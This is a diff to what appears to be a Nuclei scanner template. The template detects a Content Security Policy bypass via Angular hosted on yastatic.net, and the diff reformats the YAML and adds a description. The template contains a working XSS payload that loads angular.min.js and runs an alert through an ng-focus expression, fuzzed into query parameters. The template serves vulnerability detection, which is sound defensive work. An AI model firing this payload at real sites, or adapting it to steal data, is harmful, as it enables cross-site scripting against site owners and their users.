@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,yastatic-angular,vuln
 
+  description: The website's Content Security Policy (CSP) can be bypassed due to a vulnerability related to Yastatic Angular. This weakness could allow attackers to inject malicious code (XSS), potentially compromising user data or website integrity. The IT team should review and strengthen the CSP configuration and related application code.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "yastatic.net"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "yastatic.net"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: yastatic_angular_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: yastatic_angular_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://yastatic.net/s3/milab/js/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">'
+  payloads:
+    injection:
+    - '<script src="https://yastatic.net/s3/milab/js/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "yastatic_angular_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "yastatic_angular_csp_xss == true"
 # digest: 4a0a0047304502210081b0e4b33b9f7aaf76916801457547004b34ad7c7ea96df2b95c95029c336e8d02201d31bf67202a295919a5a1ec899d50d8977b03aa686ef3357b299c1bb2b06694:922c64590222798bb761d5b6d8e72950
